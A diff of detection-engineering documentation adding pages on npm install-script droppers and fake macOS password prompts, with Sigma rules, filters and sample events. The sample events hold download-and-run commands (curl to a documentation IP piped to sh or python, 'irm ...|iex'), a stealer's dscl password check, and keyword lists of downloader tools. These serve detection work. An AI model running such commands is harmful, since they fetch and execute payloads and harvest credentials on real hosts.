@@ -11099,9 +11099,9 @@ A [`/dev/tcp` redirection](https://detection.studio/docs/deeper/reverse-shells) 
 A rule on `ParentImage` needs more than auditd. Its records carry a parent process ID with no parent path or command line. Use a sensor or collector that looks the parent up.
 
 <details>
-<summary>14 technique pages with rules that read it</summary>
+<summary>15 technique pages with rules that read it</summary>
 
-[Agent output banners](https://detection.studio/docs/deeper/agent-banners), [Base64 offsets](https://detection.studio/docs/deeper/encoded), [Container escapes](https://detection.studio/docs/deeper/container-escape), [ESXi ransomware](https://detection.studio/docs/advanced/esxi-ransomware), [Fake system processes](https://detection.studio/docs/deeper/masquerading), [Instance metadata credentials](https://detection.studio/docs/deeper/metadata-credentials), [LD_PRELOAD rootkits](https://detection.studio/docs/deeper/ld-preload), [Log tampering](https://detection.studio/docs/deeper/log-tampering), [LOLBin downloads](https://detection.studio/docs/deeper/lolbin-downloads), [Machine-speed sessions](https://detection.studio/docs/deeper/machine-speed), [Reverse shells](https://detection.studio/docs/deeper/reverse-shells), [Silent hosts](https://detection.studio/docs/deeper/silent-hosts), [Suspicious process lineage](https://detection.studio/docs/deeper/lineage), [Defender tampering](https://detection.studio/docs/deeper/defender-tampering).
+[Agent output banners](https://detection.studio/docs/deeper/agent-banners), [Base64 offsets](https://detection.studio/docs/deeper/encoded), [Container escapes](https://detection.studio/docs/deeper/container-escape), [ESXi ransomware](https://detection.studio/docs/advanced/esxi-ransomware), [Fake system processes](https://detection.studio/docs/deeper/masquerading), [Instance metadata credentials](https://detection.studio/docs/deeper/metadata-credentials), [LD_PRELOAD rootkits](https://detection.studio/docs/deeper/ld-preload), [Log tampering](https://detection.studio/docs/deeper/log-tampering), [LOLBin downloads](https://detection.studio/docs/deeper/lolbin-downloads), [Machine-speed sessions](https://detection.studio/docs/deeper/machine-speed), [Reverse shells](https://detection.studio/docs/deeper/reverse-shells), [Silent hosts](https://detection.studio/docs/deeper/silent-hosts), [Suspicious process lineage](https://detection.studio/docs/deeper/lineage), [Defender tampering](https://detection.studio/docs/deeper/defender-tampering), [Package install scripts](https://detection.studio/docs/deeper/install-scripts).
 
 </details>
 
@@ -11212,7 +11212,21 @@ On macOS, `Image` and `CommandLine` should come from `event.exec.target`, the pr
 
 The `script` field is filled for `./install.sh` and empty for `bash install.sh`. Sensors can spot dropped events from gaps in `seq_num`. Apple's `eslogger` command prints the raw events on a test Mac.
 
-Rules that read it: [ClickFix and fake CAPTCHAs](https://detection.studio/docs/deeper/clickfix), [Log tampering](https://detection.studio/docs/deeper/log-tampering), [LOLBin downloads](https://detection.studio/docs/deeper/lolbin-downloads).
+Rules that read it: [ClickFix and fake CAPTCHAs](https://detection.studio/docs/deeper/clickfix), [Fake macOS password prompts](https://detection.studio/docs/deeper/macos-password-prompts), [Log tampering](https://detection.studio/docs/deeper/log-tampering), [LOLBin downloads](https://detection.studio/docs/deeper/lolbin-downloads).
+
+## macOS file creation
+
+| Property | Detail |
+| --- | --- |
+| Written when | A program creates a file, renames one into place or closes one that it changed, depending on which Endpoint Security events the sensor subscribes to |
+| Not written when | The path is outside the folders that the sensor watches |
+| Setting | An EDR sensor that records file events, with the launch folders in its policy |
+
+Endpoint Security has separate events for a create, a rename and a close with changes, and vendors choose which of them become a "file created" record. Copy a property list into `~/Library/LaunchAgents`, move another one in and edit a third, then check which of the three reach your SIEM. A [launch agent](https://detection.studio/docs/deeper/launch-agents) rule needs all of them.
+
+`Image` is the program that made the call. After `cp` or `tee` in a script, that is `/bin/cp` or `/usr/bin/tee`, and the script itself appears only in process events.
+
+Rules that read it: [Launch agents and daemons](https://detection.studio/docs/deeper/launch-agents).
 
 ## References
 
@@ -11224,6 +11238,7 @@ Rules that read it: [ClickFix and fake CAPTCHAs](https://detection.studio/docs/d
 - [Sysmon for Linux: TCP and UDP tracking](https://github.com/microsoft/SysmonForLinux/blob/main/networkTracker.cpp)
 - [OpenSSH: login messages in auth.c](https://github.com/openssh/openssh-portable/blob/master/auth.c)
 - [systemd: journald.conf](https://github.com/systemd/systemd/blob/main/man/journald.conf.xml)
+- [Apple: es_event_close_t](https://developer.apple.com/documentation/endpointsecurity/es_event_close_t)
 - [Apple: es_event_exec_t](https://developer.apple.com/documentation/endpointsecurity/es_event_exec_t)
 
 
@@ -13507,6 +13522,8 @@ filter:
 
 Developer tools that install with `curl ... | sh`, rustup among them, match as well. Filter each one by its exact command line on developer Macs, and leave the rule unfiltered elsewhere. If the attacker writes the loader to a file and runs it from there, the parent shows a path and you need a [LOLBin download](https://detection.studio/docs/deeper/lolbin-downloads) rule instead. Malwarebytes has also seen a variant that opens Script Editor through an `applescript://` link and avoids Terminal, which SigmaHQ's Script Editor rule in the table below covers.
 
+- [Fake macOS password prompts](https://detection.studio/docs/deeper/macos-password-prompts): The fake dialog that most of these stealers show next, and the dscl check behind it.
+
 ## Hunting tips
 
 - Read the `RunMRU` values on any host where you've seen a stealer, ahead of the process tree. The lure comment can tie a host to a campaign, and Microsoft suggests flagging fake CAPTCHA and verification strings there.
@@ -13564,6 +13581,241 @@ mshta http://localhost/test.hta
 - [Zscaler: COLDRIVER updates arsenal with BAITSWITCH and SIMPLEFIX](https://www.zscaler.com/blogs/security-research/coldriver-updates-arsenal-baitswitch-and-simplefix)
 - [John Hammond: recaptcha-phish proof of concept](https://github.com/JohnHammond/recaptcha-phish)
 - [ATT&CK T1204.004: Malicious Copy and Paste](https://attack.mitre.org/techniques/T1204/004/)
+
+
+# Package install scripts
+
+> Catch npm packages whose install scripts download and run a payload on developer machines and build workers.
+
+Source: https://detection.studio/docs/deeper/install-scripts
+
+> [!TIP] Page summary
+> - Alert when `node` starts a shell whose command line downloads something or runs AppleScript.
+> - On Windows, alert when `node.exe` starts `cmd.exe` with a script host or a downloader.
+> - Block dependency install scripts by default and wait a day before you install new versions. The poisoned axios releases were gone after three hours.
+
+A compromised npm package can run code on your developers' machines before anyone imports it, because npm starts the package's `preinstall` and `postinstall` commands during `npm install`. On 31 March 2026 two releases of axios pulled in `plain-crypto-js`, whose install hook ran `node setup.js` and fetched a remote access tool for macOS, Windows or Linux ([Microsoft](https://www.microsoft.com/en-us/security/blog/2026/04/01/mitigating-the-axios-npm-supply-chain-compromise/)).
+
+<Flow title="Processes of a malicious npm install" :steps="[
+  { label: 'npm install', sub: 'Runs in node', kind: 'process' },
+  { label: 'sh -c', sub: 'node setup.js', kind: 'process' },
+  { label: 'node setup.js', sub: 'Dropper', kind: 'process' },
+  { label: 'sh -c', sub: 'curl and run', kind: 'process', accent: true }
+]" />
+
+## Logs to collect
+
+| Log | Written when | Setting |
+| --- | --- | --- |
+| [Linux and macOS process creation](https://detection.studio/docs/sources/linux-macos#linux-process-creation) | A process calls `execve` or `execveat` successfully and starts running another program | An EDR sensor on both, or Sysmon for Linux event 1 |
+| [Windows process creation](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon#event-id-1-process-creation) | A new process starts, logged as Sysmon event 1, Security event 4688 or both | [Sysmon](https://detection.studio/docs/sources/windows-endpoint) event 1, an EDR sensor, or Security 4688 with [command lines on](https://detection.studio/docs/sources/windows#audit-policy) |
+
+## Common rule failures
+
+The obvious rule looks for `curl` started by `npm install`. It misses both droppers below. npm starts a shell, that shell starts a second `node`, and the second `node` starts yet another shell for the download, so by the time `curl` runs its parent has nothing to do with `npm install`. Check the parent in each event.
+
+```sigma live exercise focus="5-13"
+title: Download tool started by npm install
+logsource:
+  category: process_creation
+detection:
+  selection:
+    ParentCommandLine|contains:
+      - 'npm install'
+      - 'npm ci'
+    Image|endswith:
+      - '/curl'
+      - '/wget'
+      - '/osascript'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": false, "_note": "npm runs the package's install hook, as it does for harmless packages", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install axios", "CommandLine": "sh -c node setup.js", "User": "jdoe"},
+  {"_expect": true, "_note": "The Linux dropper downloads and starts its payload", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "User": "builder"},
+  {"_expect": false, "_note": "curl runs next, and its parent is the dropper's shell. The event above is the one to catch", "Image": "/usr/bin/curl", "ParentImage": "/bin/sh", "ParentCommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "CommandLine": "curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033", "User": "builder"},
+  {"_expect": true, "_note": "The macOS dropper starts its AppleScript", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c nohup osascript \"/tmp/6202033\" > /dev/null 2>&1 &", "User": "jdoe"},
+  {"_expect": false, "_note": "A developer downloads a file by hand", "Image": "/usr/bin/curl", "ParentImage": "/bin/zsh", "ParentCommandLine": "-zsh", "CommandLine": "curl -O https://example.com/data.json", "User": "jdoe"}
+]
+```
+
+Before reading on, try to match both droppers with fields that are on their own events.
+
+## Shells started by node
+
+> [!SUCCESS]- Show the answer
+> Match the shell that `node` starts, and read the download from the shell's own command line. Node's `exec()` runs its command through `/bin/sh -c` on macOS and Linux, so one event holds the parent, the shell and the payload's command.
+
+```sigma live focus="6-26"
+title: node starts a shell that downloads or runs AppleScript
+id: e4b06c92-8d17-4a5f-b3c8-51f7a9d0e263
+logsource:
+  category: process_creation
+detection:
+  selection_parent:
+    ParentImage|endswith: '/node'
+  selection_shell:
+    Image|endswith:
+      - '/sh'
+      - '/bash'
+      - '/dash'
+      - '/zsh'
+  selection_command:
+    CommandLine|contains:
+      - 'curl '
+      - 'wget '
+      - 'osascript '
+  selection_direct:
+    Image|endswith:
+      - '/curl'
+      - '/wget'
+      - '/osascript'
+  condition: selection_parent and ((selection_shell and selection_command) or selection_direct)
+level: high
+```
+```json events
+[
+  {"_expect": false, "_note": "npm runs the package's install hook, as it does for harmless packages", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install axios", "CommandLine": "sh -c node setup.js", "User": "jdoe"},
+  {"_expect": true, "_note": "The Linux dropper downloads and starts its payload", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "User": "builder"},
+  {"_expect": false, "_note": "curl runs next, and its parent is the dropper's shell. The event above is the one to catch", "Image": "/usr/bin/curl", "ParentImage": "/bin/sh", "ParentCommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "CommandLine": "curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033", "User": "builder"},
+  {"_expect": true, "_note": "The macOS dropper starts its AppleScript", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c nohup osascript \"/tmp/6202033\" > /dev/null 2>&1 &", "User": "jdoe"},
+  {"_expect": true, "_note": "A package puts the download straight into its postinstall field", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install", "CommandLine": "sh -c curl -s http://203.0.113.40/i.sh | sh", "User": "builder"},
+  {"_expect": true, "_note": "A dropper calls spawn('curl'), which needs no shell", "Image": "/usr/bin/curl", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "curl -o /tmp/ld.py http://203.0.113.40:8000/6202033", "User": "builder"},
+  {"_expect": false, "_note": "The Contoso SDK fetches its native library", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm ci", "CommandLine": "sh -c curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz", "User": "builder"},
+  {"_expect": false, "_note": "A local service checks its own health", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node server.js", "CommandLine": "/bin/sh -c curl -s http://localhost:3000/health", "User": "app"}
+]
+```
+```yaml filter focus="7-15"
+title: Known downloads from node on developer and build hosts
+logsource:
+  category: process_creation
+filter:
+  rules:
+    - e4b06c92-8d17-4a5f-b3c8-51f7a9d0e263 # node starts a shell that downloads or runs AppleScript
+  selection:
+    ParentImage|endswith: '/node'
+    CommandLine:
+      - 'sh -c curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz'
+      - 'curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz'
+      - '/bin/sh -c curl -s http://localhost:3000/health'
+      - 'curl -s http://localhost:3000/health'
+  condition: not selection
+```
+
+You should tune this rule on developer machines first, as coding agents and editors built on Node run `curl` through a shell all day and are likely to show up in the first week of results. The filter lists each command twice, with and without the shell, because `sh` can replace itself with a single `curl` that then has `node` as its parent. One download can therefore alert twice, so group the alerts by host and parent process. A filter on the word `localhost` would be shorter, and an attacker could add that word to any command. Use exact command lines. Build workers are easier, as they install the same few packages on each run, and the rule can page there from the start.
+
+## Windows install scripts
+
+`exec()` uses `cmd.exe /d /s /c` on Windows. The axios dropper there wrote a VBScript to `%TEMP%` and ran it with `cscript`. It also copied `powershell.exe` to `C:\ProgramData\wt.exe`, which a rule on [renamed binaries](https://detection.studio/docs/deeper/renamed) sees.
+
+```sigma live focus="6-19"
+title: node.exe starts a script host or downloader
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_shell:
+    ParentImage|endswith: '\node.exe'
+    Image|endswith: '\cmd.exe'
+  selection_command:
+    CommandLine|contains:
+      - 'cscript'
+      - 'wscript'
+      - 'mshta'
+      - 'curl '
+      - 'bitsadmin'
+      - 'Invoke-WebRequest'
+      - 'DownloadString'
+      - ' irm '
+      - '"irm '
+      - ' iwr '
+      - '"iwr '
+      - '|iex'
+      - '| iex'
+  condition: all of selection_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "The dropper runs its VBScript", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node setup.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"cscript \"C:\\Users\\jdoe\\AppData\\Local\\Temp\\6202033.vbs\" //nologo\"", "User": "CONTOSO\\jdoe"},
+  {"_expect": true, "_note": "A worm's preinstall script installs the Bun runtime", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node setup_bun.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"powershell -c \"irm bun.sh/install.ps1|iex\"\"", "User": "CONTOSO\\jdoe"},
+  {"_expect": false, "_note": "A build tool finishes its install", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js install", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c node install.js", "User": "CONTOSO\\jdoe"},
+  {"_expect": false, "_note": "A development server asks for the version of Git", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node server.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"git --version\"", "User": "CONTOSO\\jdoe"}
+]
+```
+
+## Payloads without a shell
+
+A dropper that stays in JavaScript can fetch its payload with Node's own HTTP client, and both rules miss it. A hook that runs `./install.sh` gets past them too, as `curl` then has the script's shell as its parent.
+
+[Shai-Hulud 2.0](https://www.microsoft.com/en-us/security/blog/2025/12/09/shai-hulud-2-0-guidance-for-detecting-investigating-and-defending-against-the-supply-chain-attack/) was visible for one step. Its `preinstall` script had a shell run `curl -fsSL https://bun.sh/install | bash`, but only on hosts without the Bun runtime, and the credential theft then ran inside Bun. Detect what such a payload has to touch.
+
+- [Secrets sweeps](https://detection.studio/docs/deeper/secrets-sweeps): One login reading several credential stores within minutes, whichever program does it.
+- [Launch agents and daemons](https://detection.studio/docs/deeper/launch-agents): Property lists that keep a payload running on a Mac.
+- [Network egress](https://detection.studio/docs/deeper/egress): First-seen destinations from build workers.
+
+## Blocking install scripts
+
+Package managers now have the control that would have stopped the axios hook. Check which version your build images carry, as an old npm runs every script.
+
+| Tool | Dependency install scripts | Delay for new versions |
+| --- | --- | --- |
+| npm 12 and later | Blocked unless the project's `allowScripts` lists the package | `min-release-age`, in days, off by default |
+| npm 11.10 and later | Run by default. Set `ignore-scripts=true` | `min-release-age`, in days, off by default |
+| pnpm 11 | Blocked unless `allowBuilds` lists the package | `minimumReleaseAge`, 1,440 minutes by default |
+| Bun | Blocked outside `trustedDependencies` and a built-in list | `minimumReleaseAge`, in seconds, off by default |
+
+A one-day delay is enough for most of these incidents. The axios maintainers' [timeline](https://github.com/axios/axios/issues/10636) has the first bad release at 00:21 UTC and its removal at 03:15. The delay also protects you from code that runs on import if someone catches the release in time, which blocking scripts can't do.
+
+## Hunting tips
+
+- Search the lockfiles in your repositories for the bad version as well as the endpoints. A build worker that ran it may already be gone.
+- Don't trust `package.json` on an affected host. The axios dropper deleted `setup.js` and put a clean manifest in its place.
+- List the distinct `sh -c` commands whose parent is `npm install` or `npm ci` over a month. That is your set of install scripts, and a new entry on a build worker is a good lead.
+- Rotate each secret the install could read, `.npmrc` tokens included, when the rule fires on a build worker.
+
+## Testing the rules
+
+These rules pass on the events shown here. They haven't run on a real Mac or Windows host yet.
+
+Make a package whose hook calls `curl` on a closed local port. The shell rule should alert on any Mac or Linux host with Node, because a project's own scripts run even where dependency scripts are blocked.
+
+```bash
+mkdir install-script-test && cd install-script-test
+```
+
+```bash
+echo 'require("child_process").exec("curl -s http://localhost:9/test")' > setup.js
+```
+
+```bash
+echo '{"name":"install-script-test","version":"1.0.0","scripts":{"postinstall":"node setup.js"}}' > package.json
+```
+
+```bash
+npm install
+```
+
+## Sigma rules on GitHub
+
+| Rule | Repository | Covers |
+| --- | --- | --- |
+| [Axios NPM Compromise Indicators - macOS](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2026/Malware/Axios-NPM-Compromise/proc_creation_macos_axios_npm_compromise_indicators.yml) | SigmaHQ/sigma | File names and commands of the axios dropper. The folder also has Linux and Windows versions |
+| [Shai-Hulud Malicious Bun Execution - Linux](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2025/Malware/Shai-Hulud/proc_creation_lnx_mal_shai_hulud_malicious_node_bun_execution.yml) | SigmaHQ/sigma | The worm's script names under Bun and Node |
+
+## References
+
+- [Microsoft: Mitigating the Axios npm supply chain compromise](https://www.microsoft.com/en-us/security/blog/2026/04/01/mitigating-the-axios-npm-supply-chain-compromise/)
+- [axios: Post mortem of the npm compromise](https://github.com/axios/axios/issues/10636)
+- [Microsoft: Shai-Hulud 2.0 guidance](https://www.microsoft.com/en-us/security/blog/2025/12/09/shai-hulud-2-0-guidance-for-detecting-investigating-and-defending-against-the-supply-chain-attack/)
+- [npm: How scripts run](https://github.com/npm/cli/blob/latest/docs/lib/content/using-npm/scripts.md)
+- [npm: Changelog, install scripts blocked in version 12](https://github.com/npm/cli/blob/latest/CHANGELOG.md)
+- [pnpm: Build settings](https://github.com/pnpm/pnpm.io/blob/main/docs/settings/build.md)
+- [Bun: Lifecycle scripts](https://github.com/oven-sh/bun/blob/main/docs/pm/lifecycle.mdx)
+- [Node.js: child_process](https://github.com/nodejs/node/blob/main/doc/api/child_process.md)
+- [Elastic: Curl Download Activity from npm Package Install](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/command_and_control_curl_download_from_npm_install.toml)
+- [ATT&CK T1195.001: Compromise Software Dependencies and Development Tools](https://attack.mitre.org/techniques/T1195/001/)
 
 
 # LOLBin downloads
@@ -24261,7 +24513,7 @@ Source: https://detection.studio/docs/deeper/snowflake-logins
 > - Tie each service account to its own source range in a filter file. One shared allowlist lets any stolen token work from any vendor's network.
 > - Put the same ranges in a Snowflake network policy. The login view arrives up to two hours late, which is long enough to copy a table.
 
-Snowflake accounts are robbed with valid credentials, so the login record is your first evidence. In 2024 UNC5537 signed in to customer accounts with passwords taken by infostealers, some of them unchanged for four years. [Mandiant](https://cloud.google.com/blog/topics/threat-intelligence/unc5537-snowflake-data-theft-extortion) and Snowflake notified about 165 organisations. In April 2026 the stolen credential was a token: attackers used ones reportedly taken from the analytics vendor Anodot to enter [its customers' Snowflake accounts](https://www.techradar.com/pro/security/snowflake-customers-suffer-data-theft-attacks-after-third-party-issue-company-confirms-unusual-activity).
+Snowflake accounts are robbed with valid credentials, so the login record is your first evidence. In 2024 UNC5537 signed in to customer accounts with passwords taken by infostealers, some of them unchanged for four years. [Mandiant](https://cloud.google.com/blog/topics/threat-intelligence/unc5537-snowflake-data-theft-extortion) and Snowflake notified about 165 organisations.
 
 Snowflake is ending password-only logins. Its [rollout plan](https://docs.snowflake.com/en/user-guide/security-mfa-rollout) set the last phase for August to October 2026, account by account, with extensions possible. Tokens and keys are what remains to steal.
 
@@ -24366,7 +24618,7 @@ filter:
 
 Each filter entry pairs a user with a range. A flat list of trusted addresses would let `SVC_LOADER`'s key pass from the monitoring vendor's network, and vendor ranges on a public cloud are shared with whoever rents a server there.
 
-People can hold OAuth tokens too. A BI tool that signs in on behalf of its users produces `OAUTH_ACCESS_TOKEN` under each person's name, so give the tool an entry with its range and client type, and no user. Don't filter on `REPORTED_CLIENT_TYPE` alone: the client sends that value itself, and [Snowflake says](https://docs.snowflake.com/en/sql-reference/account-usage/login_history) it isn't authenticated.
+People can hold OAuth tokens too. A BI tool that signs in on behalf of its users can produce `OAUTH_ACCESS_TOKEN` under each person's name. If yours does, give the tool an entry with its range and client type, and no user. Don't filter on `REPORTED_CLIENT_TYPE` alone: the client sends that value itself, and [Snowflake says](https://docs.snowflake.com/en/sql-reference/account-usage/login_history) it isn't authenticated.
 
 ## Triage
 
@@ -24419,7 +24671,6 @@ Give a test service user a programmatic access token and a network policy that a
 - [Snowflake: Planning for the deprecation of single-factor passwords](https://docs.snowflake.com/en/user-guide/security-mfa-rollout)
 - [Datadog: Threat hunting and monitoring in Snowflake](https://securitylabs.datadoghq.com/articles/a-guide-to-threat-hunting-and-monitoring-in-snowflake/)
 - [Panther: Snowflake login without MFA](https://github.com/panther-labs/panther-analysis/blob/develop/rules/snowflake_rules/snowflake_stream_login_without_mfa.yml)
-- [TechRadar: Anodot breach hits Snowflake customers](https://www.techradar.com/pro/security/snowflake-customers-suffer-data-theft-attacks-after-third-party-issue-company-confirms-unusual-activity)
 
 
 # Device code phishing
@@ -26103,6 +26354,378 @@ SigmaHQ has no host-side rule for the flags on this page. Its two escape rules r
 - [CVE Program: CVE-2022-0492, cgroup v1 release_agent](https://github.com/CVEProject/cvelistV5/blob/main/cves/2022/0xxx/CVE-2022-0492.json)
 - [ATT&CK T1611: Escape to Host](https://attack.mitre.org/techniques/T1611/)
 - [Datadog Security Labs: Escaping containers using the Dirty Pipe vulnerability](https://securitylabs.datadoghq.com/articles/dirty-pipe-container-escape-poc/)
+
+
+# Fake macOS password prompts
+
+> Catch stealers that ask for the login password in an AppleScript dialog and check it with dscl before they use it.
+
+Source: https://detection.studio/docs/deeper/macos-password-prompts
+
+> [!TIP] Page summary
+> - Alert at high severity on `dscl` with `authonly`, and exclude your device management agent by its full path.
+> - Alert at medium on `osascript` with `display dialog` and `hidden answer` in its command line, which covers lures that don't pipe the script.
+> - Restrict who can read these alerts, as the `dscl` command line can hold the user's password in clear text.
+
+A Mac stealer that runs as your user needs the login password for the keychain and for root. A dialog that looks like System Settings collects the password, and in the [ClickFix](https://detection.studio/docs/deeper/clickfix#macos-terminal-pastes) campaigns that deliver SHub and AMOS the same script then checks it against the Mac's directory service, so a mistyped one brings the dialog back.
+
+<Flow title="From the lure to the login password" :steps="[
+  { label: 'Pasted command', kind: 'action' },
+  { label: 'osascript', sub: 'Script on stdin', kind: 'process' },
+  { label: 'Password dialog', sub: 'No log event', kind: 'action' },
+  { label: 'dscl authonly', sub: 'Process event', kind: 'process', accent: true }
+]" />
+
+## Logs to collect
+
+| Log | Written when | Setting |
+| --- | --- | --- |
+| [macOS process creation](https://detection.studio/docs/sources/linux-macos#macos-process-creation) | A Mac process starts a program through `execve` or `posix_spawn` while a sensor subscribes to Endpoint Security exec events | An EDR sensor that reads Apple's Endpoint Security events |
+
+## Common rule failures
+
+A rule on the dialog's text looks natural, and it works on the examples in most write-ups, where the script follows `osascript -e`. Datadog's [analysis of MacSync and SHub](https://securitylabs.datadoghq.com/articles/tech-impersonators-clickfix-and-macos-infostealers/) shows `curl ... | osascript` instead. Compare the command lines of the stealer's two processes with the one from the help desk's script.
+
+```sigma live exercise focus="6-13"
+title: Password dialog from osascript
+logsource:
+  product: macos
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: '/osascript'
+    CommandLine|contains|all:
+      - 'display dialog'
+      - 'password'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": false, "_note": "The stealer's AppleScript arrives on stdin, so this event has no dialog text to match", "Image": "/usr/bin/osascript", "ParentImage": "/bin/zsh", "CommandLine": "osascript", "User": "jdoe"},
+  {"_expect": true, "_note": "The same script checks the password it collected", "Image": "/usr/bin/dscl", "ParentImage": "/usr/bin/osascript", "CommandLine": "dscl . authonly jdoe Example-Passw0rd", "User": "jdoe"},
+  {"_expect": false, "_note": "The help desk's script tells the user that a password expires soon", "Image": "/usr/bin/osascript", "ParentImage": "/bin/bash", "CommandLine": "osascript -e display dialog \"Your Contoso password expires in 3 days\" buttons {\"OK\"}", "User": "jdoe"}
+]
+```
+
+Before reading on, try to write a rule that alerts on the stealer and leaves the help desk alone. The first event carries no script text, so the signal has to come from the second.
+
+## Matching the password check
+
+> [!SUCCESS]- Show the answer
+> Match the check that follows the dialog. `dscl . authonly <user> <password>` tests a login without starting a session. Both spellings are in use: Datadog quotes `authonly` from SHub's script, and [Microsoft](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/) reports `-authonly`. A `contains` on `authonly` matches either one.
+
+```sigma live focus="7-10"
+title: Password checked with dscl
+id: 0b7e5c1d-6f42-4a8e-9d35-2c81f0a4e697
+logsource:
+  product: macos
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: '/dscl'
+    CommandLine|contains: 'authonly'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A stealer's AppleScript checks the typed password", "Image": "/usr/bin/dscl", "ParentImage": "/usr/bin/osascript", "CommandLine": "dscl . authonly jdoe Example-Passw0rd", "User": "jdoe"},
+  {"_expect": true, "_note": "A shell script uses the other spelling", "Image": "/usr/bin/dscl", "ParentImage": "/bin/zsh", "CommandLine": "dscl . -authonly jdoe Example-Passw0rd", "User": "jdoe"},
+  {"_expect": false, "_note": "An inventory script reads the user's record", "Image": "/usr/bin/dscl", "ParentImage": "/bin/bash", "CommandLine": "dscl . -read /Users/jdoe UserShell", "User": "root"},
+  {"_expect": false, "_note": "The device management agent checks a password that it is about to sync", "Image": "/usr/bin/dscl", "ParentImage": "/usr/local/jamf/bin/jamf", "CommandLine": "dscl . -authonly jdoe Example-Passw0rd", "User": "root"}
+]
+```
+```yaml filter focus="8-11"
+title: Device management checks local passwords
+logsource:
+  product: macos
+  category: process_creation
+filter:
+  rules:
+    - 0b7e5c1d-6f42-4a8e-9d35-2c81f0a4e697 # Password checked with dscl
+  selection:
+    ParentImage: '/usr/local/jamf/bin/jamf'
+    User: 'root'
+  condition: not selection
+```
+
+Device management and identity agents are the expected false positives. Elastic's [endpoint rule for the same command](https://github.com/elastic/protections-artifacts/blob/main/behavior/rules/macos/execution_suspicious_dscl_auth_validation.toml) excludes a dozen of them, Jamf, Intune, JumpCloud and Kandji included, so copy the path for the one you run from that list. The agent may start `dscl` through a shell, and then `ParentImage` is the shell. Filter on your sensor's grandparent or responsible-process field in that case, and leave shells out of the filter.
+
+> [!WARNING] The alert can contain a password
+> An endpoint sensor records the whole command line. AppleScript's `do shell script` passes the command through `sh -c`, so the shell's own event can hold the password too. Mask both before they reach a ticket or a chat channel, and reset the user's password even if the malware was blocked.
+
+## Prompts on the command line
+
+Some scripts do pass the dialog as an argument, and a second rule covers those. `hidden answer` turns the text box into a password field, so the pair separates a prompt from an ordinary message box.
+
+```sigma live focus="6-13"
+title: osascript asks for hidden input
+logsource:
+  product: macos
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: '/osascript'
+    CommandLine|contains|all:
+      - 'display dialog'
+      - 'hidden answer'
+  condition: selection
+level: medium
+```
+```json events
+[
+  {"_expect": true, "_note": "The Atomic Red Team prompt", "Image": "/usr/bin/osascript", "ParentImage": "/bin/bash", "CommandLine": "osascript -e display dialog \"To perform a security update MacOS needs your passphrase.\" with title \"MacOS Security Update\" default answer \"\" with icon stop with hidden answer", "User": "jdoe"},
+  {"_expect": false, "_note": "The help desk's reminder has no input field", "Image": "/usr/bin/osascript", "ParentImage": "/bin/bash", "CommandLine": "osascript -e display dialog \"Your Contoso password expires in 3 days\" buttons {\"OK\"}", "User": "jdoe"}
+]
+```
+
+Medium is the right level. Enrolment and disk encryption scripts ask for the password the same way, and each needs a filter on its full parent path.
+
+## Stealers that skip the check
+
